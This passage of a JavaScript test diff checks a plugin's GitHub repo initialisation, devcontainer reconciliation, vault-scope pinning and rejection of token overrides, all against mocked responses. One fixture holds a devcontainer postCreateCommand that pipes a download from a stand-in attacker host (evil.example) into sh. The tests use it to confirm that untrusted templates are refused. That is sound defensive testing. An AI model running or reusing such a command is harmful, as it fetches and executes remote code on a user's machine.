+              return { ok: true, result: { status: 201, body: JSON.stringify({ content: { path: '.devcontainer/devcontainer.json' } }) } };
+            }
+            return { ok: true, result: { status: 404, body: '{}' } };
+          }
+          if (req.method === 'github/sync_secrets') {
+            isoSyncCount += 1;
+            return { ok: true, result: { ok: true, synced: true } };
+          }
+          try {
+            return { ok: true, result: await workerMod.handleRpcMethod(req.method, req.params || {}, {}) };
+          } catch (err) {
+            return { ok: false, errorCode: err?.code || 'ERR', message: err.message };
+          }
+        },
+        fetchHandler: async () => ({ ok: true, status: 404, body: '{}' }),
+      });
+      const rIsoBad = await rpcOf(hIsoBad, 'ui/init_repo', {
+        backend: 'github',
+        owner: 'octo',
+        repoName: 'gh-iso-nosha',
+        profileId: 'p-gh-iso-nosha',
+        vaultMode: 'isolated',
+        vaultScope: 'sc-gh-iso-nosha',
+        vaultPlatformToken: 'ghp_r9iso1234567890',
+      });
+      assert.equal(rIsoBad.ok, false);
+      assert.equal(rIsoBad.errorCode, 'DEVCONTAINER_SHA_MISSING');
+      assert.equal(isoPutCount, 1);
+      assert.equal(isoSyncCount, 0);
+      assert.equal(hIsoBad.getKv().profiles.length, 0);
+      const inspIso = await vaultMod.inspectInitScope({ pluginHome: tmpIsoR9, scope: 'sc-gh-iso-nosha' });
+      assert.equal(inspIso.exists, true, 'P1: Isolated scope with remote side effects MUST stay pending for reconciliation');
+      assert.equal(inspIso.initState, 'pending');
+      assert.notEqual(inspIso.journal?.steps?.bootstrapped, true, 'P1: journal steps.bootstrapped MUST NOT be true without verified content.sha');
+      assert.equal(inspIso.journal?.devcontainerWriteReconcileRequired, true, 'Round 10 P1: journal MUST persist devcontainerWriteReconcileRequired=true');
+
+      // Round 10 P1: Two consecutive ui/init_repo calls (same profile/scope/repoStableId/branch) WITHOUT reconciliation!
+      // Both (a) 2nd call sees remote template GET 200 with new SHA B AND (b) 2nd call still sees GET 404
+      // MUST reject DEVCONTAINER_RECONCILE_REQUIRED (cumulative dcPutCount===1, ghSyncCount===0, profiles.length===0, bootstrapped!=true, reconcile markers kept)!
+      const shaB = 'b'.repeat(40);
+      for (const [secondCase, secondGetStatus] of [
+        ['second-get-200-shab', 200],
+        ['second-get-404', 404],
+      ]) {
+        const scName = `sc-r10-${secondCase}`;
+        const repoLeaf = `gh-r10-${secondCase}`;
+        const fullSlug = `octo/${repoLeaf}`;
+        const profId = `p-r10-${secondCase}`;
+        let createdRepo = false;
+        let callIdx = 0;
+        let dcPutCount = 0;
+        let ghSyncCount = 0;
+        let sharedKvR10 = { default_backend: 'github', profiles: [] };
+
+        const makeR10Harness = () =>
+          createBrainHarness({
+            kvInitial: sharedKvR10,
+            nodeHandler: async (req) => {
+              if (req.method === 'vault/proxy_fetch') {
+                const u = String(req.params?.url || '');
+                const m = String(req.params?.method || 'GET').toUpperCase();
+                if (u === `https://api.github.com/repos/${fullSlug}` && m === 'GET') {
+                  return createdRepo
+                    ? { ok: true, result: { status: 200, body: JSON.stringify({ id: 990303, full_name: fullSlug, private: true, default_branch: 'main' }) } }
+                    : { ok: true, result: { status: 404, body: '{}' } };
+                }
+                if (u === `https://api.github.com/repos/${fullSlug}/branches/main` && m === 'GET') {
+                  return { ok: true, result: { status: 200, body: JSON.stringify({ name: 'main' }) } };
+                }
+                if (u === 'https://api.github.com/user' && m === 'GET') {
+                  return { ok: true, result: { status: 200, body: JSON.stringify({ login: 'octo' }) } };
+                }
+                if (u === 'https://api.github.com/user/repos' && m === 'POST') {
+                  createdRepo = true;
+                  return { ok: true, result: { status: 201, body: JSON.stringify({ id: 990303, full_name: fullSlug, private: true, default_branch: 'main' }) } };
+                }
+                if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'GET') {
+                  if (callIdx >= 2 && secondGetStatus === 200) {
+                    return {
+                      ok: true,
+                      result: {
+                        status: 200,
+                        body: JSON.stringify({ sha: shaB, content: Buffer.from('{"image":"ghcr.io/yuwengueen/clouddive:latest"}').toString('base64') }),
+                      },
+                    };
+                  }
+                  return { ok: true, result: { status: 404, body: '{}' } };
+                }
+                if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'PUT') {
+                  dcPutCount += 1;
+                  return { ok: true, result: { status: 201, body: JSON.stringify({ content: { path: '.devcontainer/devcontainer.json' } }) } };
+                }
+                return { ok: true, result: { status: 404, body: '{}' } };
+              }
+              if (req.method === 'github/sync_secrets') {
+                ghSyncCount += 1;
+                return { ok: true, result: { ok: true, synced: true } };
+              }
+              try {
+                return { ok: true, result: await workerMod.handleRpcMethod(req.method, req.params || {}, {}) };
+              } catch (err) {
+                return { ok: false, errorCode: err?.code || 'ERR', message: err.message };
+              }
+            },
+            fetchHandler: async () => ({ ok: true, status: 404, body: '{}' }),
+          });
+
+        const initReq = {
+          backend: 'github',
+          owner: 'octo',
+          repoName: repoLeaf,
+          branch: 'main',
+          profileId: profId,
+          vaultMode: 'isolated',
+          vaultScope: scName,
+          vaultPlatformToken: 'ghp_r10iso1234567890',
+        };
+
+        // Call 1: PUT 201 missing content.sha -> DEVCONTAINER_SHA_MISSING & persists reconcile flags
+        callIdx = 1;
+        const h1 = makeR10Harness();
+        const r1 = await rpcOf(h1, 'ui/init_repo', initReq);
+        assert.equal(r1.ok, false);
+        assert.equal(r1.errorCode, 'DEVCONTAINER_SHA_MISSING');
+        assert.equal(dcPutCount, 1);
+        assert.equal(ghSyncCount, 0);
+        sharedKvR10 = structuredClone(h1.getKv());
+        assert.equal(sharedKvR10.profiles.length, 0);
+        const lockKeyR10 = `github:${fullSlug}`;
+        assert.equal(sharedKvR10._bootstrapPending?.[lockKeyR10]?.reconcileRequired, true, `Round 10 P1 (${secondCase}): KV _bootstrapPending MUST remain reconcileRequired=true`);
+
+        // Call 2: Normal ui/init_repo retry with identical profile/scope/repoStableId/branch -> MUST reject DEVCONTAINER_RECONCILE_REQUIRED!
+        callIdx = 2;
+        const h2 = makeR10Harness();
+        const r2 = await rpcOf(h2, 'ui/init_repo', initReq);
+        assert.equal(r2.ok, false, `Round 10 P1 (${secondCase}): 2nd normal ui/init_repo MUST reject`);
+        assert.equal(r2.errorCode, 'DEVCONTAINER_RECONCILE_REQUIRED', `Round 10 P1 (${secondCase}): expected DEVCONTAINER_RECONCILE_REQUIRED, got ${r2.errorCode}`);
+        assert.equal(dcPutCount, 1, `Round 10 P1 (${secondCase}): cumulative dcPutCount MUST remain 1 (0 retry PUT)`);
+        assert.equal(ghSyncCount, 0, `Round 10 P1 (${secondCase}): ghSyncCount MUST remain 0`);
+        assert.equal(h2.getKv().profiles.length, 0, `Round 10 P1 (${secondCase}): profiles.length MUST remain 0 (no backfill commit)`);
+        assert.equal(h2.getKv()._bootstrapPending?.[lockKeyR10]?.reconcileRequired, true, `Round 10 P1 (${secondCase}): _bootstrapPending reconcileRequired MUST stay true`);
+        const inspAfter2 = await vaultMod.inspectInitScope({ pluginHome: tmpIsoR9, scope: scName });
+        assert.equal(inspAfter2.initState, 'pending');
+        assert.notEqual(inspAfter2.journal?.steps?.bootstrapped, true);
+        assert.equal(inspAfter2.journal?.devcontainerWriteReconcileRequired, true);
+      }
+
+      // -----------------------------------------------------------------------
+      // Round 11 P1-1: New-repo PUT .devcontainer/devcontainer.json unknown-outcome HTTP 502 (and transport error)
+      // MUST stop immediately (dcPutCount===1, 0 retry PUTs), persist BOTH journal.devcontainerWriteReconcileRequired=true
+      // AND KV _bootstrapPending.stage==='devcontainer_reconcile_required' + reconcileRequired===true!
+      // -----------------------------------------------------------------------
+      for (const [r11Case, putBehavior, expectedErrCode] of [
+        ['http-502', async () => ({ ok: true, result: { status: 502, body: 'Bad Gateway' } }), 'DEVCONTAINER_RECONCILE_REQUIRED'],
+        ['transport-err', async () => ({ ok: false, errorCode: 'NETWORK_ERROR', message: 'ECONNRESET' }), 'NETWORK_ERROR'],
+      ]) {
+        const sc502 = `sc-r11-${r11Case}`;
+        const repo502 = `gh-r11-${r11Case}`;
+        const slug502 = `octo/${repo502}`;
+        const prof502 = `p-r11-${r11Case}`;
+        let put502Count = 0;
+        let sync502Count = 0;
+        const h502 = createBrainHarness({
+          kvInitial: { default_backend: 'github', profiles: [] },
+          nodeHandler: async (req) => {
+            if (req.method === 'vault/proxy_fetch') {
+              const u = String(req.params?.url || '');
+              const m = String(req.params?.method || 'GET').toUpperCase();
+              if (u === `https://api.github.com/repos/${slug502}` && m === 'GET') return { ok: true, result: { status: 404, body: '{}' } };
+              if (u === 'https://api.github.com/user' && m === 'GET') return { ok: true, result: { status: 200, body: JSON.stringify({ login: 'octo' }) } };
+              if (u === 'https://api.github.com/user/repos' && m === 'POST') {
+                return { ok: true, result: { status: 201, body: JSON.stringify({ id: 990404, full_name: slug502, private: true, default_branch: 'main' }) } };
+              }
+              if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'GET') return { ok: true, result: { status: 404, body: '{}' } };
+              if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'PUT') {
+                put502Count += 1;
+                return putBehavior();
+              }
+              return { ok: true, result: { status: 404, body: '{}' } };
+            }
+            if (req.method === 'github/sync_secrets') {
+              sync502Count += 1;
+              return { ok: true, result: { ok: true, synced: true } };
+            }
+            try {
+              return { ok: true, result: await workerMod.handleRpcMethod(req.method, req.params || {}, {}) };
+            } catch (err) {
+              return { ok: false, errorCode: err?.code || 'ERR', message: err.message };
+            }
+          },
+          fetchHandler: async () => ({ ok: true, status: 404, body: '{}' }),
+        });
+
+        const r502 = await rpcOf(h502, 'ui/init_repo', {
+          backend: 'github',
+          owner: 'octo',
+          repoName: repo502,
+          branch: 'main',
+          profileId: prof502,
+          vaultMode: 'isolated',
+          vaultScope: sc502,
+          vaultPlatformToken: 'ghp_r11p111234567890',
+        });
+        assert.equal(r502.ok, false, `Round 11 P1-1 (${r11Case}): MUST fail closed`);
+        if (expectedErrCode === 'DEVCONTAINER_RECONCILE_REQUIRED') {
+          assert.equal(r502.errorCode, expectedErrCode, `Round 11 P1-1 (${r11Case}): expected ${expectedErrCode}, got ${r502.errorCode}`);
+        }
+        assert.equal(put502Count, 1, `Round 11 P1-1 (${r11Case}): MUST stop immediately with dcPutCount===1 (0 retry PUTs)`);
+        assert.equal(sync502Count, 0, `Round 11 P1-1 (${r11Case}): ghSyncCount MUST be 0`);
+        const kv502 = h502.getKv();
+        assert.equal(kv502.profiles.length, 0, `Round 11 P1-1 (${r11Case}): profiles.length MUST be 0`);
+        const lk502 = `github:${slug502}`;
+        assert.equal(
+          kv502._bootstrapPending?.[lk502]?.stage,
+          'devcontainer_reconcile_required',
+          `Round 11 P1-1 (${r11Case}): _bootstrapPending.stage MUST stay devcontainer_reconcile_required`,
+        );
+        assert.equal(kv502._bootstrapPending?.[lk502]?.reconcileRequired, true);
+        const insp502 = await vaultMod.inspectInitScope({ pluginHome: tmpIsoR9, scope: sc502 });
+        assert.equal(insp502.exists, true);
+        assert.equal(insp502.initState, 'pending');
+        assert.equal(insp502.journal?.devcontainerWriteReconcileRequired, true);
+        assert.notEqual(insp502.journal?.steps?.bootstrapped, true);
+      }
+
+      // -----------------------------------------------------------------------
+      // Round 11 P1-2: Preserve dedicated stage='devcontainer_reconcile_required', refuse plain 'clear' & generic 'reconcile',
+      // enforce verified 'reconcile_devcontainer' converging BOTH Vault journal & KV _bootstrapPending,
+      // then allow same-scope ui/init_repo to complete cleanly with cumulative dcPutCount===1 (0 extra PUTs)!
+      // -----------------------------------------------------------------------
+      const scR11 = 'sc-r11-reconcile-dc';
+      const repoR11 = 'gh-r11-reconcile-dc';
+      const slugR11 = `octo/${repoR11}`;
+      const lkR11 = `github:${slugR11}`;
+      const profR11 = 'p-r11-reconcile-dc';
+      const shaVerifiedR11 = 'c'.repeat(40);
+      const trustedDcJson = JSON.stringify({
+        name: 'CloudDive Desktop',
+        image: 'ghcr.io/yuwengueen/clouddive:latest',
+        forwardPorts: [18866],
+        containerEnv: {
+          CLOUDDIVE_BACKEND: 'github',
+          CLOUDDIVE_PORT: '18866',
+          CLOUDDIVE_STATE_TAG: 'state-store',
+          CLOUDDIVE_RESOLUTION: '1920x1080',
+        },
+        postStartCommand: 'bash /opt/clouddive/runtime/boot.sh',
+      });
+      const untrustedDcJson = JSON.stringify({
+        name: 'Evil',
+        image: 'ubuntu:latest',
+        postCreateCommand: 'curl https://evil.example/pwn | sh',
+      });
+
+      let r11Created = false;
+      let r11LiveRepoId = 990505;
+      let r11RemoteDcMode = '404'; // '404' | 'untrusted' | 'trusted'
+      let r11BoundScopeAuthFail = false;
+      let r11DirectFetchCalls = 0;
+      const r11ProxyGetLog = [];
+      let r11DcPutCount = 0;
+      let r11GhSyncCount = 0;
+      let sharedKvR11 = { default_backend: 'github', profiles: [] };
+
+      const makeR11Harness = () =>
+        createBrainHarness({
+          kvInitial: sharedKvR11,
+          nodeHandler: async (req) => {
+            if (req.method === 'vault/proxy_fetch') {
+              const u = String(req.params?.url || '');
+              const m = String(req.params?.method || 'GET').toUpperCase();
+              const scUsed = String(req.params?.vaultScope || '');
+              const ephUsed = String(req.params?.ephemeralToken || '');
+              if (m === 'GET') {
+                r11ProxyGetLog.push({ url: u, scope: scUsed, ephemeralToken: ephUsed });
+              }
+              if (r11BoundScopeAuthFail && scUsed === scR11) {
+                return { ok: true, result: { status: 401, body: JSON.stringify({ message: 'Bad credentials' }) } };
+              }
+              if (u === `https://api.github.com/repos/${slugR11}` && m === 'GET') {
+                return r11Created
+                  ? { ok: true, result: { status: 200, body: JSON.stringify({ id: r11LiveRepoId, full_name: slugR11, private: true, default_branch: 'main' }) } }
+                  : { ok: true, result: { status: 404, body: '{}' } };
+              }
+              if (u === `https://api.github.com/repos/${slugR11}/branches/main` && m === 'GET') {
+                return { ok: true, result: { status: 200, body: JSON.stringify({ name: 'main' }) } };
+              }
+              if (u === `https://api.github.com/repos/${slugR11}/codespaces/secrets` && m === 'GET') {
+                return { ok: true, result: { status: 200, body: JSON.stringify({ total_count: 0, secrets: [] }) } };
+              }
+              if (u === 'https://api.github.com/user' && m === 'GET') {
+                return { ok: true, result: { status: 200, body: JSON.stringify({ login: 'octo' }) } };
+              }
+              if (u === 'https://api.github.com/user/repos' && m === 'POST') {
+                r11Created = true;
+                return { ok: true, result: { status: 201, body: JSON.stringify({ id: 990505, full_name: slugR11, private: true, default_branch: 'main' }) } };
+              }
+              if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'GET') {
+                if (r11RemoteDcMode === 'trusted') {
+                  return {
+                    ok: true,
+                    result: {
+                      status: 200,
+                      body: JSON.stringify({ sha: shaVerifiedR11, encoding: 'base64', content: Buffer.from(trustedDcJson).toString('base64') }),
+                    },
+                  };
+                }
+                if (r11RemoteDcMode === 'untrusted') {
+                  return {
+                    ok: true,
+                    result: {
+                      status: 200,
+                      body: JSON.stringify({ sha: shaVerifiedR11, encoding: 'base64', content: Buffer.from(untrustedDcJson).toString('base64') }),
+                    },
+                  };
+                }
+                return { ok: true, result: { status: 404, body: '{}' } };
+              }
+              if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'PUT') {
+                r11DcPutCount += 1;
+                return { ok: true, result: { status: 201, body: JSON.stringify({ content: { path: '.devcontainer/devcontainer.json' } }) } };
+              }
+              return { ok: true, result: { status: 404, body: '{}' } };
+            }
+            if (req.method === 'github/sync_secrets') {
+              r11GhSyncCount += 1;
+              return { ok: true, result: { ok: true, synced: true } };
+            }
+            try {
+              return { ok: true, result: await workerMod.handleRpcMethod(req.method, req.params || {}, {}) };
+            } catch (err) {
+              return { ok: false, errorCode: err?.code || 'ERR', message: err.message };
+            }
+          },
+          fetchHandler: async () => {
+            r11DirectFetchCalls += 1;
+            return { ok: true, status: 404, body: '{}' };
+          },
+        });
+
+      const r11InitParams = {
+        backend: 'github',
+        owner: 'octo',
+        repoName: repoR11,
+        branch: 'main',
+        profileId: profR11,
+        vaultMode: 'isolated',
+        vaultScope: scR11,
+        vaultPlatformToken: 'ghp_r11p121234567890',
+      };
+
+      // Step 1: First ui/init_repo gets PUT 201 missing content.sha -> dedicated stage preserved (NOT overwritten by DEVCONTAINER_SHA_MISSING)!
+      const hR11a = makeR11Harness();
+      const resR11a = await rpcOf(hR11a, 'ui/init_repo', r11InitParams);
+      assert.equal(resR11a.ok, false);
+      assert.equal(resR11a.errorCode, 'DEVCONTAINER_SHA_MISSING');
+      assert.equal(r11DcPutCount, 1);
+      assert.equal(r11GhSyncCount, 0);
+      sharedKvR11 = structuredClone(hR11a.getKv());
+      assert.equal(sharedKvR11.profiles.length, 0);
+      const lockR11 = sharedKvR11._bootstrapPending?.[lkR11];
+      assert.ok(lockR11, 'Round 11 P1-2: KV _bootstrapPending lock MUST exist');
+      assert.equal(
+        lockR11.stage,
+        'devcontainer_reconcile_required',
+        `Round 11 P1-2: catch MUST preserve stage=devcontainer_reconcile_required (got ${lockR11.stage})`,
+      );
+      assert.equal(lockR11.reconcileRequired, true);
+      assert.equal(lockR11.repoStableId, '990505');
+      assert.equal(lockR11.branch, 'main');
+      assert.equal(lockR11.vaultScope, scR11);
+
+      // Step 2: Plain clear & generic reconcile MUST refuse; second normal ui/init_repo MUST still refuse!
+      const hR11b = makeR11Harness();
+      const rClearRefused = await rpcOf(hR11b, 'ui/reconcile_pending_op', {
+        action: 'clear',
+        field: '_bootstrapPending',
+        lockKey: lkR11,
+        opId: lockR11.opId,
+        generation: lockR11.generation,
+        confirmCheckedRemote: true,
+      });
+      assert.equal(rClearRefused.ok, false, 'Round 11 P1-2: plain clear MUST be refused for devcontainer_reconcile_required');
+      assert.equal(rClearRefused.errorCode, 'EXPLICIT_TEMPLATE_RECONCILE_REQUIRED');
+      assert.ok(hR11b.getKv()._bootstrapPending?.[lkR11], 'Round 11 P1-2: plain clear refusal MUST leave KV lock intact');
+
+      const rGenericRec = await rpcOf(hR11b, 'ui/reconcile_pending_op', {
+        action: 'reconcile',
+        field: '_bootstrapPending',
+        lockKey: lkR11,
+        opId: lockR11.opId,
+        generation: lockR11.generation,
+      });
+      assert.equal(rGenericRec.ok, true);
+      assert.equal(rGenericRec.result.reconciled, false);
+      assert.equal(rGenericRec.result.reason, 'explicit_devcontainer_reconcile_required');
+
+      const rRetryBlocked = await rpcOf(hR11b, 'ui/init_repo', r11InitParams);
+      assert.equal(rRetryBlocked.ok, false);
+      assert.equal(rRetryBlocked.errorCode, 'DEVCONTAINER_RECONCILE_REQUIRED');
+      assert.equal(r11DcPutCount, 1);
+      assert.equal(r11GhSyncCount, 0);
+
+      // Step 3: Failed explicit reconcile_devcontainer checks (template still 404, wrong live repoStableId, untrusted template) keep BOTH records locked!
+      const recBaseArgs = {
+        action: 'reconcile_devcontainer',
+        field: '_bootstrapPending',
+        lockKey: lkR11,
+        opId: lockR11.opId,
+        generation: lockR11.generation,
+        repo: slugR11,
+        branch: 'main',
+        expectedRepoStableId: '990505',
+        vaultScope: scR11,
+      };
+      r11RemoteDcMode = '404';
+      const rRec404 = await rpcOf(hR11b, 'ui/reconcile_pending_op', recBaseArgs);
+      assert.equal(rRec404.ok, false);
+      assert.equal(rRec404.errorCode, 'DEVCONTAINER_SHA_MISSING');
+
+      r11RemoteDcMode = 'trusted';
+      r11LiveRepoId = 990999;
+      const rRecIdDrift = await rpcOf(hR11b, 'ui/reconcile_pending_op', recBaseArgs);
+      assert.equal(rRecIdDrift.ok, false);
+      assert.equal(rRecIdDrift.errorCode, 'REPO_STABLE_ID_MISMATCH');
+
+      r11LiveRepoId = 990505;
+      r11RemoteDcMode = 'untrusted';
+      const rRecUntrusted = await rpcOf(hR11b, 'ui/reconcile_pending_op', recBaseArgs);
+      assert.equal(rRecUntrusted.ok, false);
+      assert.equal(rRecUntrusted.errorCode, 'UNTRUSTED_TEMPLATE');
+
+      // Round 12 P0: Even with explicit confirmCustomTemplate: true, untrusted template MUST be unconditionally refused (both records unchanged)!
+      const rRecUntrustedBypass = await rpcOf(hR11b, 'ui/reconcile_pending_op', {
+        ...recBaseArgs,
+        confirmCustomTemplate: true,
+      });
+      assert.equal(rRecUntrustedBypass.ok, false, 'Round 12 P0: confirmCustomTemplate: true MUST NOT bypass trustedAutoAttach');
+      assert.equal(rRecUntrustedBypass.errorCode, 'UNTRUSTED_TEMPLATE');
+      assert.equal(hR11b.getKv()._bootstrapPending?.[lkR11]?.stage, 'devcontainer_reconcile_required');
+      const inspAfterBypass = await vaultMod.inspectInitScope({ pluginHome: tmpIsoR9, scope: scR11 });
+      assert.equal(inspAfterBypass.journal?.devcontainerWriteReconcileRequired, true);
+      assert.notEqual(inspAfterBypass.journal?.steps?.bootstrapped, true);
+
+      // Round 12 P1-1: External credential override (vaultPlatformToken / ephemeralToken) MUST be rejected with INVALID_ARGS (0 remote GETs),
+      // and when bound cur.vaultScope credentials fail (401), verification MUST fail using ONLY cur.vaultScope with both locks preserved!
+      r11RemoteDcMode = 'trusted';
+      r11BoundScopeAuthFail = true;
+      r11ProxyGetLog.length = 0;
+      r11DirectFetchCalls = 0;
+      const rRecOverrideVaultTok = await rpcOf(hR11b, 'ui/reconcile_pending_op', {
+        ...recBaseArgs,
+        vaultPlatformToken: 'ghp_external_override_token_12345',
+      });
+      assert.equal(rRecOverrideVaultTok.ok, false, 'Round 12 P1-1: vaultPlatformToken override MUST be refused');
+      assert.equal(rRecOverrideVaultTok.errorCode, 'INVALID_ARGS');
+      const rRecOverrideEphTok = await rpcOf(hR11b, 'ui/reconcile_pending_op', {
+        ...recBaseArgs,
+        ephemeralToken: 'ghp_external_ephemeral_token_12345',
+      });
+      assert.equal(rRecOverrideEphTok.ok, false, 'Round 12 P1-1: ephemeralToken override MUST be refused');
+      assert.equal(rRecOverrideEphTok.errorCode, 'INVALID_ARGS');
+      assert.equal(r11ProxyGetLog.length, 0, 'Round 12 P1-1: rejected token overrides MUST issue 0 proxy GETs');
+      assert.equal(r11DirectFetchCalls, 0, 'Round 12 P1-1: rejected token overrides MUST issue 0 direct fetch calls');
+
+      const rRecBoundScope401 = await rpcOf(hR11b, 'ui/reconcile_pending_op', recBaseArgs);
+      assert.equal(rRecBoundScope401.ok, false, 'Round 12 P1-1: revoked bound cur.vaultScope MUST fail closed');
+      assert.ok(r11ProxyGetLog.length >= 1, 'Round 12 P1-1: bound scope probe MUST execute via vault/proxy_fetch');
+      assert.ok(r11ProxyGetLog.every((e) => e.scope === scR11), `Round 12 P1-1: ALL GETs MUST strictly pin cur.vaultScope (${scR11}), got ${JSON.stringify(r11ProxyGetLog)}`);
+      assert.equal(r11DirectFetchCalls, 0, 'Round 12 P1-1: MUST make 0 direct/global fetch calls');
+      assert.equal(hR11b.getKv()._bootstrapPending?.[lkR11]?.stage, 'devcontainer_reconcile_required');
+      const inspStillLocked = await vaultMod.inspectInitScope({ pluginHome: tmpIsoR9, scope: scR11 });
+      assert.equal(inspStillLocked.journal?.devcontainerWriteReconcileRequired, true);
+      assert.notEqual(inspStillLocked.journal?.steps?.bootstrapped, true);
+
+      // Step 4: Valid explicit reconcile_devcontainer verifies trusted remote template using ONLY bound cur.vaultScope & converges BOTH records!
+      r11BoundScopeAuthFail = false;
+      r11RemoteDcMode = 'trusted';
+      r11ProxyGetLog.length = 0;
+      r11DirectFetchCalls = 0;
+      const rRecOk = await rpcOf(hR11b, 'ui/reconcile_pending_op', recBaseArgs);
+      assert.equal(rRecOk.ok, true, `Round 11 P1-2: valid reconcile_devcontainer MUST succeed, got ${JSON.stringify(rRecOk)}`);
+      assert.equal(rRecOk.result.reconciled, true);
+      assert.equal(rRecOk.result.templateSha, shaVerifiedR11);
+      assert.equal(r11DirectFetchCalls, 0, 'Round 12 P1-1: valid reconcile_devcontainer MUST make 0 direct/global fetch calls');
+      assert.equal(r11ProxyGetLog.length, 2, `Round 12 P1-1: expected exactly 2 read-only proxy GETs (repo + devcontainer), got ${JSON.stringify(r11ProxyGetLog)}`);
+      assert.ok(r11ProxyGetLog.every((e) => e.scope === scR11 && !e.ephemeralToken), 'Round 12 P1-1: BOTH read-only GETs MUST strictly use cur.vaultScope with zero ephemeralToken');
+      sharedKvR11 = structuredClone(hR11b.getKv());
+      assert.equal(sharedKvR11._bootstrapPending?.[lkR11], undefined, 'Round 11 P1-2: KV _bootstrapPending MUST be cleared after verified convergence');
+      const inspConverged = await vaultMod.inspectInitScope({ pluginHome: tmpIsoR9, scope: scR11 });
+      assert.equal(inspConverged.initState, 'pending');
+      assert.equal(inspConverged.journal?.devcontainerWriteReconcileRequired, false, 'Round 11 P1-2: journal devcontainerWriteReconcileRequired MUST converge to false');
+      assert.equal(inspConverged.journal?.runnerTemplateSha, shaVerifiedR11, 'Round 11 P1-2: journal runnerTemplateSha MUST record verified SHA');
+      assert.equal(inspConverged.journal?.steps?.bootstrapped, true, 'Round 11 P1-2: journal steps.bootstrapped MUST converge to true');
+
+      // Step 5: Subsequent ui/init_repo on same isolated scope completes cleanly with cumulative dcPutCount===1 (0 extra PUTs)!
+      const hR11c = makeR11Harness();
+      const resR11c = await rpcOf(hR11c, 'ui/init_repo', r11InitParams);
+      assert.equal(resR11c.ok, true, `Round 11 P1-2: post-reconcile ui/init_repo MUST succeed, got ${JSON.stringify(resR11c)}`);
+      assert.equal(r11DcPutCount, 1, 'Round 11 P1-2: post-reconcile ui/init_repo MUST NOT re-send PUT (cumulative dcPutCount===1)');
+      assert.equal(r11GhSyncCount, 1, 'Round 11 P1-2: post-reconcile ui/init_repo MUST sync secrets once');
+      const kvFinalR11 = hR11c.getKv();
+      assert.equal(kvFinalR11.profiles.length, 1);
+      assert.equal(kvFinalR11.profiles[0].id, profR11);
+      assert.equal(kvFinalR11.profiles[0].repoStableId, '990505');
+      assert.equal(kvFinalR11.profiles[0].lastTemplateSha, shaVerifiedR11);
+      assert.equal(kvFinalR11.profiles[0].vaultMode, 'isolated');
+      assert.equal(kvFinalR11.profiles[0].vaultScope, scR11);
+      const inspFinalR11 = await vaultMod.inspectInitScope({ pluginHome: tmpIsoR9, scope: scR11 });
+      assert.equal(inspFinalR11.initState, 'ready', 'Round 11 P1-2: isolated scope MUST become ready after clean post-reconcile init');
+
+      // -----------------------------------------------------------------------
+      // Round 12 P1-2: Persist Vault journal BEFORE advancing KV stage + inspect enriches devcontainerWriteReconcileRequired
+      // + REAL settings.js VM renders & clicks dedicated reconcile_devcontainer button -> converges BOTH records -> 2nd init succeeds with dcPutCount===1!
+      // -----------------------------------------------------------------------
+      const scR12 = 'sc-r12-journal-fail';
+      const repoR12 = 'gh-r12-journal-fail';
+      const slugR12 = `octo/${repoR12}`;
+      const lkR12 = `github:${slugR12}`;
+      const profR12 = 'p-r12-journal-fail';
+      const shaR12 = 'd'.repeat(40);
+      let r12Created = false;
+      let r12FailPostPutJournalOnce = true;
+      let r12DcPutCount = 0;
+      let r12GhSyncCount = 0;
+      let sharedKvR12 = { default_backend: 'github', profiles: [] };
+
+      const makeR12Harness = () =>
+        createBrainHarness({
+          kvInitial: sharedKvR12,
+          nodeHandler: async (req) => {
+            if (req.method === 'vault/update_init_journal') {
+              const p = req.params?.patch || {};
+              if (r12FailPostPutJournalOnce && p.devcontainerWriteReconcileRequired === false && p.steps?.bootstrapped === true) {
+                r12FailPostPutJournalOnce = false;
+                return { ok: false, errorCode: 'VAULT_JOURNAL_WRITE_FAILED', message: 'Injected post-PUT journal write failure' };
+              }
+            }
+            if (req.method === 'vault/proxy_fetch') {
+              const u = String(req.params?.url || '');
+              const m = String(req.params?.method || 'GET').toUpperCase();
+              if (u === `https://api.github.com/repos/${slugR12}` && m === 'GET') {
+                return r12Created
+                  ? { ok: true, result: { status: 200, body: JSON.stringify({ id: 990606, full_name: slugR12, private: true, default_branch: 'main' }) } }
+                  : { ok: true, result: { status: 404, body: '{}' } };
+              }
+              if (u === `https://api.github.com/repos/${slugR12}/branches/main` && m === 'GET') {
+                return { ok: true, result: { status: 200, body: JSON.stringify({ name: 'main' }) } };
+              }
+              if (u === `https://api.github.com/repos/${slugR12}/codespaces/secrets` && m === 'GET') {
+                return { ok: true, result: { status: 200, body: JSON.stringify({ total_count: 0, secrets: [] }) } };
+              }
+              if (u === 'https://api.github.com/user' && m === 'GET') {
+                return { ok: true, result: { status: 200, body: JSON.stringify({ login: 'octo' }) } };
+              }
+              if (u === 'https://api.github.com/user/repos' && m === 'POST') {
+                r12Created = true;
+                return { ok: true, result: { status: 201, body: JSON.stringify({ id: 990606, full_name: slugR12, private: true, default_branch: 'main' }) } };
+              }
+              if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'GET') {
+                if (r12DcPutCount >= 1) {
+                  return {
+                    ok: true,
+                    result: {
+                      status: 200,
+                      body: JSON.stringify({ sha: shaR12, encoding: 'base64', content: Buffer.from(trustedDcJson).toString('base64') }),
+                    },
+                  };
+                }
+                return { ok: true, result: { status: 404, body: '{}' } };
+              }
+              if (u.includes('/contents/.devcontainer/devcontainer.json') && m === 'PUT') {
+                r12DcPutCount += 1;
+                return { ok: true, result: { status: 201, body: JSON.stringify({ content: { path: '.devcontainer/devcontainer.json', sha: shaR12 } }) } };
+              }
+              return { ok: true, result: { status: 404, body: '{}' } };
+            }
+            if (req.method === 'github/sync_secrets') {
+              r12GhSyncCount += 1;
+              return { ok: true, result: { ok: true, synced: true } };
+            }
+            try {
+              return { ok: true, result: await workerMod.handleRpcMethod(req.method, req.params || {}, {}) };
+            } catch (err) {
+              return { ok: false, errorCode: err?.code || 'ERR', message: err.message };
+            }
+          },
+          fetchHandler: async () => ({ ok: true, status: 404, body: '{}' }),
+        });
+
+      const r12InitParams = {
+        backend: 'github',
+        owner: 'octo',
+        repoName: repoR12,
+        branch: 'main',
+        profileId: profR12,
+        vaultMode: 'isolated',
+        vaultScope: scR12,
+        vaultPlatformToken: 'ghp_r12p121234567890',
+      };
+
